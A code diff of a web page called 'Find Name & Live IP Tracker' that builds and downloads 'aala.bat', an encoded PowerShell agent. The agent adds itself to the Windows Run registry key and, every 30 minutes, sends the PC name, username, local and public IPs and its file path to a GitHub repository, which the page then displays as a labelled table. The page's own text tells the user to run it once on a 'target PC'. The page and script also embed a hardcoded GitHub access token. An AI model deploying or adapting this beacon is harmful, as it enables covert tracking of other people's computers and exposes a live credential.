@@ -14,7 +14,7 @@
         <div class="brand-mark">FN</div>
         <div>
           <h1>Find Name &amp; Live IP Tracker</h1>
-          <p class="subtitle">Auto-syncing live IP &amp; path tracker with multi-fallback <code>aala.bat</code> and owner labeling</p>
+          <p class="subtitle">Auto-syncing live IP &amp; path tracker with 30-min <code>aala.bat</code> agent and owner labeling</p>
         </div>
       </div>
       <div class="row" style="margin-bottom: 0;">
@@ -27,15 +27,43 @@
       </div>
     </header>
 
+    <!-- Instant Current IP Checker Card -->
+    <section class="card">
+      <div class="card-title">
+        <h2>Instant Current IP Check (Browser Live)</h2>
+        <div class="row" style="margin-bottom: 0;">
+          <span class="pill" id="liveCheckStatus">Ready to check</span>
+          <button class="btn btn-gold" type="button" onclick="checkCurrentIpNow()">Check Current IP Now</button>
+          <button class="btn btn-outline btn-sm" type="button" onclick="copyCurrentCheckedIp()">Copy IP</button>
+        </div>
+      </div>
+
+      <div class="row" style="align-items: center; gap: 16px; flex-wrap: wrap;">
+        <div>
+          <div class="helper">Current Public IP</div>
+          <div id="instantPublicIp" style="font-size: 1.4rem; font-weight: 700;">—</div>
+        </div>
+        <div>
+          <div class="helper">Last Checked At</div>
+          <div id="instantCheckedAt">—</div>
+        </div>
+        <div>
+          <div class="helper">Source / Provider</div>
+          <div id="instantIpSource">—</div>
+        </div>
+      </div>
+    </section>
+
     <!-- Live System IP Logs & Custom Owner Naming -->
     <section class="card">
       <div class="card-title">
         <h2>Live System IPs, Script Paths &amp; Assigned Names</h2>
         <div class="row" style="margin-bottom: 0;">
           <span class="pill" id="ipLogCount">0 Records</span>
+          <span class="pill" id="nextSyncTimer">Next 30m Sync: 30:00</span>
           <span class="feedback" id="statusFeedback">Auto-sync ready</span>
           <button class="btn btn-outline btn-sm" type="button" onclick="copyBatScript()">Copy BAT</button>
-          <button class="btn btn-gold btn-sm" type="button" onclick="fetchAllData(true)">Sync Now</button>
+          <button class="btn btn-gold btn-sm" type="button" onclick="syncNow()">Sync Now</button>
         </div>
       </div>
 
@@ -62,7 +90,7 @@
           </tbody>
         </table>
       </div>
-      <p class="helper">Drop <code>aala.bat</code> anywhere on any PC and run once — it sends its exact path, IPs, and PC info automatically via multi-fallback channels and registers startup persistence.</p>
+      <p class="helper">Drop <code>aala.bat</code> anywhere on any PC and run once — it registers startup run, syncs immediately, and keeps checking every 30 minutes.</p>
     </section>
 
     <!-- Quick Name & Reference Directory -->
@@ -93,6 +121,7 @@
       branch: "main",
       historyPath: "history.json",
       labelsPath: "pc_labels.json",
+      syncIntervalSec: 1800,
       tParts: [
         "github_pat_11A3L2SQA07uGDHOWumLBf",
         "_QQ5TUWBqRqWr1eKzPAlZJoFqoTUpxMfBLAlQURGRI9fTFPJIND7whNlBIxP"
@@ -107,9 +136,19 @@
     let entries = JSON.parse(localStorage.getItem(NAMES_KEY) || "[]");
     let isFetchingLiveData = false;
     let lastJsonSignature = "";
+    let remainingSec = REPO_CFG.syncIntervalSec;
 
     function getToken() {
       return REPO_CFG.tParts.join("");
+    }
+
+    function encodeUtf8Base64(str) {
+      const bytes = new TextEncoder().encode(str);
+      let bin = "";
+      for (let i = 0; i < bytes.length; i++) {
+        bin += String.fromCharCode(bytes[i]);
+      }
+      return btoa(bin);
     }
 
     function escapeHtml(val) {
@@ -129,6 +168,91 @@
       }
     }
 
+    async function checkCurrentIpNow() {
+      const ipEl = document.getElementById("instantPublicIp");
+      const timeEl = document.getElementById("instantCheckedAt");
+      const srcEl = document.getElementById("instantIpSource");
+      const badgeEl = document.getElementById("liveCheckStatus");
+
+      badgeEl.textContent = "Checking...";
+      ipEl.textContent = "Checking...";
+
+      const endpoints = [
+        { name: "api.ipify.org", url: "https://api.ipify.org?format=json", parse: async (r) => (await r.json()).ip },
+        { name: "ipwho.is", url: "https://ipwho.is/", parse: async (r) => (await r.json()).ip },
+        { name: "icanhazip.com", url: "https://icanhazip.com", parse: async (r) => (await r.text()).trim() }
+      ];
+
+      let foundIp = null;
+      let foundSource = "None";
+
+      for (const ep of endpoints) {
+        try {
+          const ctrl = new AbortController();
+          const timer = setTimeout(() => ctrl.abort(), 6000);
+          const res = await fetch(ep.url, { cache: "no-store", signal: ctrl.signal });
+          clearTimeout(timer);
+          if (!res.ok) continue;
+          const candidate = String(await ep.parse(res) || "").trim();
+          if (candidate && candidate.length < 64) {
+            foundIp = candidate;
+            foundSource = ep.name;
+            break;
+          }
+        } catch (_) {}
+      }
+
+      const checkedTime = new Date().toLocaleTimeString();
+      timeEl.textContent = checkedTime;
+
+      if (foundIp) {
+        ipEl.textContent = foundIp;
+        srcEl.textContent = foundSource;
+        badgeEl.textContent = "Live IP Found";
+        setStatus(`Current IP checked: ${foundIp}`);
+      } else {
+        ipEl.textContent = "Check Failed";
+        srcEl.textContent = "Network / Blocked";
+        badgeEl.textContent = "Error";
+        setStatus("Could not fetch current IP right now.");
+      }
+
+      fetchAllData(false);
+    }
+
+    function copyCurrentCheckedIp() {
+      const ip = document.getElementById("instantPublicIp").textContent.trim();
+      if (!ip || ip === "—" || ip === "Checking..." || ip === "Check Failed") {
+        setStatus("Click 'Check Current IP Now' first.");
+        return;
+      }
+      navigator.clipboard?.writeText(ip).then(() => {
+        setStatus(`Copied IP: ${ip}`);
+      }).catch(() => {
+        setStatus("Clipboard blocked by browser.");
+      });
+    }
+
+    function formatCountdown(sec) {
+      const safe = Math.max(0, sec);
+      const mins = String(Math.floor(safe / 60)).padStart(2, "0");
+      const rem = String(safe % 60).padStart(2, "0");
+      return `${mins}:${rem}`;
+    }
+
+    function updateTimerBadge() {
+      const el = document.getElementById("nextSyncTimer");
+      if (el) {
+        el.textContent = `Next 30m Sync: ${formatCountdown(remainingSec)}`;
+      }
+    }
+
+    function syncNow() {
+      remainingSec = REPO_CFG.syncIntervalSec;
+      updateTimerBadge();
+      fetchAllData(true);
+    }
+
     function generateBatText() {
       const p1 = REPO_CFG.tParts[0];
       const p2 = REPO_CFG.tParts[1];
@@ -140,99 +264,116 @@
         "$branch = '" + REPO_CFG.branch + "'",
         "$path   = '" + REPO_CFG.historyPath + "'",
         "$token  = '" + p1 + "' + '" + p2 + "'",
-        "$self   = $env:SELF_PATH",
+        "$self   = if ($env:SELF_PATH) { $env:SELF_PATH } else { $MyInvocation.MyCommand.Path }",
+        "$intervalSec = 1800",
         "$baseDir = [Environment]::GetFolderPath('CommonApplicationData')",
         "$workDir = Join-Path $baseDir 'IpHistory'",
         "$cacheFile = Join-Path $workDir 'last_state.txt'",
         "$queueFile = Join-Path $workDir 'pending_queue.json'",
+        "$lockFile  = Join-Path $workDir 'agent.lock'",
         "New-Item -ItemType Directory -Path $workDir -Force | Out-Null",
         "try {",
         "  $runKey = 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run'",
         "  New-ItemProperty -Path $runKey -Name 'MakeJEasyIpAgent' -Value ('\"' + $self + '\"') -PropertyType String -Force | Out-Null",
         "} catch {}",
-        "$pub = $null",
-        "$ipSources = @('https://api.ipify.org','https://ifconfig.me/ip','https://icanhazip.com','https://ipinfo.io/ip')",
-        "for ($w = 0; $w -lt 12 -and -not $pub; $w++) {",
-        "  foreach ($src in $ipSources) {",
-        "    try {",
-        "      $val = (Invoke-RestMethod -Uri $src -TimeoutSec 5).ToString().Trim()",
-        "      if ($val -and $val.Length -lt 64) { $pub = $val; break }",
-        "    } catch {}",
-        "  }",
-        "  if (-not $pub) { Start-Sleep -Seconds 5 }",
-        "}",
-        "if (-not $pub) { $pub = 'Offline / Local-Only' }",
-        "$pc = $env:COMPUTERNAME",
-        "$user = $env:USERNAME",
-        "$ips = @(Get-NetIPAddress -AddressFamily IPv4 | Where-Object { $_.IPAddress -notlike '127.*' -and $_.IPAddress -notlike '169.254.*' } | Select-Object -ExpandProperty IPAddress)",
-        "$loc = if ($ips.Count -gt 0) { $ips -join ', ' } else { 'N/A' }",
-        "$stateKey = \"$loc|$pub|$self\"",
-        "$prevState = if (Test-Path $cacheFile) { (Get-Content $cacheFile -Raw).Trim() } else { '' }",
-        "$ev = if (-not $prevState) { 'First Run & Path Linked' } elseif ($stateKey -ne $prevState) { 'IP / Path Updated' } else { 'Auto Sync / Heartbeat' }",
-        "$now = Get-Date -Format 'yyyy-MM-dd HH:mm:ss'",
-        "$newRecord = [PSCustomObject]@{ time=$now; pcName=$pc; userName=$user; event=$ev; localIp=$loc; publicIp=$pub; scriptPath=$self; channel='REST-API' }",
-        "$pending = @()",
-        "if (Test-Path $queueFile) {",
-        "  try { $qRaw = Get-Content $queueFile -Raw; if ($qRaw) { $pending = @($qRaw | ConvertFrom-Json) } } catch {}",
-        "}",
-        "$batch = @($pending) + @($newRecord)",
-        "$headers = @{ Authorization = ('Bearer ' + $token); Accept = 'application/vnd.github+json' }",
-        "$apiUrl = \"https://api.github.com/repos/$owner/$repo/contents/$path\"",
-        "$pushed = $false",
-        "for ($attempt = 1; $attempt -le 5 -and -not $pushed; $attempt++) {",
+        "$currentPid = $PID",
+        "if (Test-Path $lockFile) {",
         "  try {",
-        "    $sha = $null",
-        "    $existingEntries = @()",
-        "    try {",
-        "      $getRes = Invoke-RestMethod -Uri ($apiUrl + '?ref=' + $branch) -Headers $headers -TimeoutSec 12",
-        "      $sha = $getRes.sha",
-        "      $b64Clean = ($getRes.content -replace '\\s','')",
-        "      if ($b64Clean) {",
-        "        $jsonStr = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($b64Clean))",
-        "        $parsed = $jsonStr | ConvertFrom-Json",
-        "        if ($parsed) { $existingEntries = @($parsed) }",
-        "      }",
-        "    } catch {}",
-        "    $merged = @($existingEntries) + @($batch)",
-        "    $outJson = $merged | ConvertTo-Json -Depth 5",
-        "    $outB64 = [System.Convert]::ToBase64String([System.Text.Encoding]::UTF8.GetBytes($outJson))",
-        "    $body = @{ message = \"Auto IP sync $pc ($now)\"; content = $outB64; branch = $branch }",
-        "    if ($sha) { $body.sha = $sha }",
-        "    Invoke-RestMethod -Uri $apiUrl -Method Put -Headers $headers -Body ($body | ConvertTo-Json -Depth 4) -ContentType 'application/json' -TimeoutSec 15 | Out-Null",
-        "    $pushed = $true",
-        "    if (Test-Path $queueFile) { Remove-Item $queueFile -Force }",
-        "    Set-Content -Path $cacheFile -Value $stateKey -NoNewline",
-        "  } catch { Start-Sleep -Seconds (Get-Random -Minimum 2 -Maximum 6) }",
+        "    $oldPid = [int](Get-Content $lockFile -Raw).Trim()",
+        "    if ($oldPid -ne $currentPid -and (Get-Process -Id $oldPid -ErrorAction SilentlyContinue)) { exit 0 }",
+        "  } catch {}",
         "}",
-        "if (-not $pushed) {",
-        "  $newRecord.channel = 'Queued-Fallback'",
-        "  (@($batch) | ConvertTo-Json -Depth 5) | Set-Content -Path $queueFile -Encoding UTF8",
-        "  if (Get-Command git -ErrorAction SilentlyContinue) {",
-        "    $gitRepoDir = Join-Path $workDir 'repo_sync'",
-        "    if (-not (Test-Path (Join-Path $gitRepoDir '.git'))) {",
-        "      git clone --depth 1 --branch $branch \"https://x-access-token:$token@github.com/$owner/$repo.git\" $gitRepoDir 2>$null | Out-Null",
+        "Set-Content -Path $lockFile -Value $currentPid -NoNewline",
+        "function Sync-IpOnce([string]$mode) {",
+        "  $pub = $null",
+        "  $ipSources = @('https://api.ipify.org','https://ifconfig.me/ip','https://icanhazip.com','https://ipinfo.io/ip')",
+        "  for ($w = 0; $w -lt 12 -and -not $pub; $w++) {",
+        "    foreach ($src in $ipSources) {",
+        "      try {",
+        "        $val = (Invoke-RestMethod -Uri $src -TimeoutSec 5).ToString().Trim()",
+        "        if ($val -and $val.Length -lt 64) { $pub = $val; break }",
+        "      } catch {}",
         "    }",
-        "    if (Test-Path (Join-Path $gitRepoDir '.git')) {",
-        "      git -C $gitRepoDir pull origin $branch --rebase 2>$null | Out-Null",
-        "      $targetJson = Join-Path $gitRepoDir $path",
-        "      $gArr = @()",
-        "      if (Test-Path $targetJson) { try { $gArr = @((Get-Content $targetJson -Raw | ConvertFrom-Json)) } catch {} }",
-        "      foreach ($item in $batch) { $item.channel = 'Git-CLI-Fallback' }",
-        "      (@($gArr) + @($batch) | ConvertTo-Json -Depth 5) | Set-Content -Path $targetJson -Encoding UTF8",
-        "      git -C $gitRepoDir config user.name 'MakeJEasyAgent' 2>$null | Out-Null",
-        "      git -C $gitRepoDir config user.email 'agent@makejeasy.local' 2>$null | Out-Null",
-        "      git -C $gitRepoDir add $path 2>$null | Out-Null",
-        "      git -C $gitRepoDir commit -m \"Git fallback sync $pc $now\" 2>$null | Out-Null",
-        "      if (git -C $gitRepoDir push origin $branch 2>$null) {",
-        "        if (Test-Path $queueFile) { Remove-Item $queueFile -Force }",
-        "        Set-Content -Path $cacheFile -Value $stateKey -NoNewline",
+        "    if (-not $pub) { Start-Sleep -Seconds 5 }",
+        "  }",
+        "  if (-not $pub) { $pub = 'Offline / Local-Only' }",
+        "  $pc = $env:COMPUTERNAME",
+        "  $user = $env:USERNAME",
+        "  $ips = @(Get-NetIPAddress -AddressFamily IPv4 | Where-Object { $_.IPAddress -notlike '127.*' -and $_.IPAddress -notlike '169.254.*' } | Select-Object -ExpandProperty IPAddress)",
+        "  $loc = if ($ips.Count -gt 0) { $ips -join ', ' } else { 'N/A' }",
+        "  $stateKey = \"$loc|$pub|$self\"",
+        "  $prevState = if (Test-Path $cacheFile) { (Get-Content $cacheFile -Raw).Trim() } else { '' }",
+        "  $ev = if (-not $prevState) { \"$mode: First Run & Path Linked\" } elseif ($stateKey -ne $prevState) { \"$mode: IP / Path Updated\" } else { \"$mode: 30m Auto Sync\" }",
+        "  $now = Get-Date -Format 'yyyy-MM-dd HH:mm:ss'",
+        "  $newRecord = [PSCustomObject]@{ time=$now; pcName=$pc; userName=$user; event=$ev; localIp=$loc; publicIp=$pub; scriptPath=$self; channel='REST-API' }",
+        "  $pending = @()",
+        "  if (Test-Path $queueFile) {",
+        "    try { $qRaw = Get-Content $queueFile -Raw; if ($qRaw) { $pending = @($qRaw | ConvertFrom-Json) } } catch {}",
+        "  }",
+        "  $batch = @($pending) + @($newRecord)",
+        "  $headers = @{ Authorization = ('Bearer ' + $token); Accept = 'application/vnd.github+json' }",
+        "  $apiUrl = \"https://api.github.com/repos/$owner/$repo/contents/$path\"",
+        "  $pushed = $false",
+        "  for ($attempt = 1; $attempt -le 5 -and -not $pushed; $attempt++) {",
+        "    try {",
+        "      $sha = $null",
+        "      $existingEntries = @()",
+        "      try {",
+        "        $getRes = Invoke-RestMethod -Uri ($apiUrl + '?ref=' + $branch) -Headers $headers -TimeoutSec 12",
+        "        $sha = $getRes.sha",
+        "        $b64Clean = ($getRes.content -replace '\\s','')",
+        "        if ($b64Clean) {",
+        "          $jsonStr = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($b64Clean))",
+        "          $parsed = $jsonStr | ConvertFrom-Json",
+        "          if ($parsed) { $existingEntries = @($parsed) }",
+        "        }",
+        "      } catch {}",
+        "      $merged = @($existingEntries) + @($batch)",
+        "      $outJson = $merged | ConvertTo-Json -Depth 5",
+        "      $outB64 = [System.Convert]::ToBase64String([System.Text.Encoding]::UTF8.GetBytes($outJson))",
+        "      $body = @{ message = \"Auto IP sync $pc ($now)\"; content = $outB64; branch = $branch }",
+        "      if ($sha) { $body.sha = $sha }",
+        "      Invoke-RestMethod -Uri $apiUrl -Method Put -Headers $headers -Body ($body | ConvertTo-Json -Depth 4) -ContentType 'application/json' -TimeoutSec 15 | Out-Null",
+        "      $pushed = $true",
+        "      if (Test-Path $queueFile) { Remove-Item $queueFile -Force }",
+        "      Set-Content -Path $cacheFile -Value $stateKey -NoNewline",
+        "    } catch { Start-Sleep -Seconds (Get-Random -Minimum 2 -Maximum 6) }",
+        "  }",
+        "  if (-not $pushed) {",
+        "    $newRecord.channel = 'Queued-Fallback'",
+        "    (@($batch) | ConvertTo-Json -Depth 5) | Set-Content -Path $queueFile -Encoding UTF8",
+        "    if (Get-Command git -ErrorAction SilentlyContinue) {",
+        "      $gitRepoDir = Join-Path $workDir 'repo_sync'",
+        "      if (-not (Test-Path (Join-Path $gitRepoDir '.git'))) {",
+        "        git clone --depth 1 --branch $branch \"https://x-access-token:$token@github.com/$owner/$repo.git\" $gitRepoDir 2>$null | Out-Null",
+        "      }",
+        "      if (Test-Path (Join-Path $gitRepoDir '.git')) {",
+        "        git -C $gitRepoDir pull origin $branch --rebase 2>$null | Out-Null",
+        "        $targetJson = Join-Path $gitRepoDir $path",
+        "        $gArr = @()",
+        "        if (Test-Path $targetJson) { try { $gArr = @((Get-Content $targetJson -Raw | ConvertFrom-Json)) } catch {} }",
+        "        foreach ($item in $batch) { $item.channel = 'Git-CLI-Fallback' }",
+        "        (@($gArr) + @($batch) | ConvertTo-Json -Depth 5) | Set-Content -Path $targetJson -Encoding UTF8",
+        "        git -C $gitRepoDir config user.name 'MakeJEasyAgent' 2>$null | Out-Null",
+        "        git -C $gitRepoDir config user.email 'agent@makejeasy.local' 2>$null | Out-Null",
+        "        git -C $gitRepoDir add $path 2>$null | Out-Null",
+        "        git -C $gitRepoDir commit -m \"Git fallback sync $pc $now\" 2>$null | Out-Null",
+        "        if (git -C $gitRepoDir push origin $branch 2>$null) {",
+        "          if (Test-Path $queueFile) { Remove-Item $queueFile -Force }",
+        "          Set-Content -Path $cacheFile -Value $stateKey -NoNewline",
+        "        }",
         "      }",
         "    }",
         "  }",
+        "}",
+        "Sync-IpOnce 'Startup'",
+        "while ($true) {",
+        "  Start-Sleep -Seconds $intervalSec",
+        "  Sync-IpOnce 'Every-30m'",
         "}"
       ].join("\n");
 
-      const encodedPs = btoa(unescape(encodeURIComponent(psScript)));
+      const encodedPs = encodeUtf8Base64(psScript);
 
       return [
         "@echo off",
@@ -254,7 +395,7 @@
       a.click();
       a.remove();
       URL.revokeObjectURL(url);
-      setStatus("Downloaded aala.bat — drop anywhere on a system and run.");
+      setStatus("Downloaded aala.bat (Startup + Every 30m) — run once on target PC.");
     }
 
     function copyBatScript() {
@@ -283,17 +424,18 @@
       } catch (_) {}
     }
 
-    async function saveIpLabel(idx) {
-      const row = ipLogs[idx];
-      if (!row) return;
-      const inputEl = document.getElementById(`label-input-${idx}`);
+    async function saveIpLabelFromButton(btnEl) {
+      const deviceKey = btnEl?.dataset?.deviceKey || "";
+      const inputEl = btnEl?.closest("div")?.querySelector("input[type='text']");
       const labelVal = inputEl ? inputEl.value.trim() : "";
-      const key = getDeviceKey(row);
+      const sampleRow = ipLogs.find(r => getDeviceKey(r) === deviceKey);
+
+      if (!deviceKey) return;
 
       if (labelVal) {
-        pcLabels[key] = labelVal;
+        pcLabels[deviceKey] = labelVal;
       } else {
-        delete pcLabels[key];
+        delete pcLabels[deviceKey];
       }
       localStorage.setItem(LOCAL_LABELS_KEY, JSON.stringify(pcLabels));
       lastJsonSignature = "";
@@ -317,9 +459,9 @@
           }
         } catch (_) {}
 
-        const contentB64 = btoa(unescape(encodeURIComponent(JSON.stringify(pcLabels, null, 2))));
+        const contentB64 = encodeUtf8Base64(JSON.stringify(pcLabels, null, 2));
         const body = {
-          message: `Label ${row.pcName || "system"} as ${labelVal || "Unassigned"}`,
+          message: `Label ${sampleRow?.pcName || deviceKey} as ${labelVal || "Unassigned"}`,
           content: contentB64,
           branch: REPO_CFG.branch
         };
@@ -332,9 +474,9 @@
         });
 
         if (!putRes.ok) throw new Error(`HTTP ${putRes.status}`);
-        setStatus(`Saved "${labelVal || "Cleared"}" for ${row.pcName}.`);
+        setStatus(`Saved "${labelVal || "Cleared"}" for ${sampleRow?.pcName || deviceKey}.`);
       } catch (_) {
-        setStatus(`Saved "${labelVal || "Cleared"}" locally & synced.`);
+        setStatus(`Saved "${labelVal || "Cleared"}" locally & queued.`);
       }
     }
 
@@ -374,7 +516,7 @@
         if (!hasExistingRows) {
           ipLogs = [];
           document.getElementById("ipLogCount").textContent = "0 Records";
-          tbody.innerHTML = `<tr><td colspan="6" style="color: var(--text-muted);">Waiting for first <code>aala.bat</code> sync... Download <code>aala.bat</code>, run it anywhere on any system, and live records will appear automatically.</td></tr>`;
+          tbody.innerHTML = `<tr><td colspan="6" style="color: var(--text-muted);">Waiting for first <code>aala.bat</code> sync... Download <code>aala.bat</code>, run it once on any system, and live records will appear automatically.</td></tr>`;
         }
         if (notify) setStatus("Waiting for first system sync...");
       } finally {
@@ -388,20 +530,24 @@
       const countEl = document.getElementById("ipLogCount");
 
       const activeInput = document.activeElement;
-      const activeId = activeInput && activeInput.id && activeInput.id.startsWith("label-input-") ? activeInput.id : null;
+      const activeKey = activeInput && activeInput.dataset && activeInput.dataset.deviceKey ? activeInput.dataset.deviceKey : null;
 
-      const indexed = ipLogs.map((item, idx) => ({ item, idx, ownerName: pcLabels[getDeviceKey(item)] || "" }));
-      const filtered = indexed.filter(({ item, ownerName }) =>
-        ownerName.toLowerCase().includes(q) ||
-        (item.pcName || "").toLowerCase().includes(q) ||
-        (item.userName || "").toLowerCase().includes(q) ||
-        (item.localIp || "").toLowerCase().includes(q) ||
-        (item.publicIp || "").toLowerCase().includes(q) ||
-        (item.scriptPath || "").toLowerCase().includes(q) ||
-        (item.channel || "").toLowerCase().includes(q) ||
-        (item.event || "").toLowerCase().includes(q) ||
-        (item.time || "").toLowerCase().includes(q)
-      );
+      const filtered = ipLogs
+        .map((item) => {
+          const deviceKey = getDeviceKey(item);
+          return { item, deviceKey, ownerName: pcLabels[deviceKey] || "" };
+        })
+        .filter(({ item, ownerName }) =>
+          ownerName.toLowerCase().includes(q) ||
+          (item.pcName || "").toLowerCase().includes(q) ||
+          (item.userName || "").toLowerCase().includes(q) ||
+          (item.localIp || "").toLowerCase().includes(q) ||
+          (item.publicIp || "").toLowerCase().includes(q) ||
+          (item.scriptPath || "").toLowerCase().includes(q) ||
+          (item.channel || "").toLowerCase().includes(q) ||
+          (item.event || "").toLowerCase().includes(q) ||
+          (item.time || "").toLowerCase().includes(q)
+        );
 
       countEl.textContent = `${filtered.length} ${filtered.length === 1 ? "Record" : "Records"}`;
 
@@ -410,13 +556,13 @@
         return;
       }
 
-      tbody.innerHTML = filtered.map(({ item, idx, ownerName }) => `
+      tbody.innerHTML = filtered.map(({ item, deviceKey, ownerName }) => `
         <tr>
           <td>${escapeHtml(item.time || "—")}</td>
           <td>
             <div style="display:flex; gap:6px; align-items:center; min-width:220px;">
-              <input id="label-input-${idx}" type="text" value="${escapeHtml(ownerName)}" placeholder="Kiss ki IP hai? Name likhein..." style="padding:6px 9px; font-size:12.5px;" />
-              <button class="btn btn-gold btn-sm" type="button" onclick="saveIpLabel(${idx})">Save</button>
+              <input data-device-key="${escapeHtml(deviceKey)}" type="text" value="${escapeHtml(ownerName)}" placeholder="Kiss ki IP hai? Name likhein..." style="padding:6px 9px; font-size:12.5px;" />
+              <button class="btn btn-gold btn-sm" type="button" data-device-key="${escapeHtml(deviceKey)}" onclick="saveIpLabelFromButton(this)">Save</button>
             </div>
           </td>
           <td>
@@ -433,8 +579,8 @@
         </tr>
       `).join("");
 
-      if (activeId) {
-        const el = document.getElementById(activeId);
+      if (activeKey) {
+        const el = tbody.querySelector(`input[data-device-key="${CSS.escape(activeKey)}"]`);
         if (el) el.focus();
       }
     }
@@ -492,13 +638,18 @@
     }
 
     renderNames();
+    updateTimerBadge();
     fetchAllData(false);
 
     setInterval(() => {
-      if (!document.hidden) {
+      if (remainingSec > 0) {
+        remainingSec -= 1;
+      } else {
+        remainingSec = REPO_CFG.syncIntervalSec;
         fetchAllData(false);
       }
-    }, 12000);
+      updateTimerBadge();
+    }, 1000);
 
     document.addEventListener("visibilitychange", () => {
       if (!document.hidden) {
